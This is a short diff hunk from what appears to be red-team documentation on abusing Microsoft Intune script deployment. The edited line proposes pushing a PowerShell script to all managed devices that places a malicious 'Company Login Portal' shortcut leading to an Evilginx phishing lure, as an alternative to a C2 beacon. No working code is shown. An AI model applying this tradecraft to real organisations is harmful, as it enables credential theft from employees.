@@ -332,7 +332,7 @@ Verified creation and assignment options in Microsoft Intune admin center:
 
 > NOTE: Used 'Deploy-PrinterSettings.ps1' as the actual script name instead of supplied value to `--script`. Recommended updating this in code to suit target env.
 
-Another option here instead of running a beacon or similar could be to deploy a PowerShell script to all devices that creates a malicious 'Company Login Portal' desktop shortcut:
+Another option here instead of running a beacon could be to deploy a PowerShell script to all devices that creates a malicious 'Company Login Portal' desktop shortcut that points to an Evilginx lure:
 
 ```powershell
 # define target url and shortcut name
